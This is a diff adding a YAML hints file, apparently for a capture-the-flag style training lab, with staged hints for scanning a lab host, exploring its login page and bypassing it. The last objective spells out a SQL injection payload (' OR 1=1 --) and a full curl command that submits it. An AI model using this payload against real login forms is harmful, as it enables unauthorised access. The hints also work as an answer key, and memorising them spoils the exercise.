@@ -1,0 +1,18 @@
+- objectiveId: obj-enum
+  hints:
+    - "nmap -sV 10.10.20.13"
+    - "Port 80 should be open with an HTTP service."
+  cost: 3
+
+- objectiveId: obj-explore
+  hints:
+    - "curl http://10.10.20.13/"
+    - "The /login page submits to POST /login."
+  cost: 3
+
+- objectiveId: obj-bypass
+  hints:
+    - "The query is: SELECT * FROM users WHERE username=... AND password=..."
+    - "Close the username quote, then force the condition true: username=' OR 1=1 --"
+    - "Use: curl -X POST -d \"username=' OR 1=1 --&password=x\" http://10.10.20.13/login"
+  cost: 5
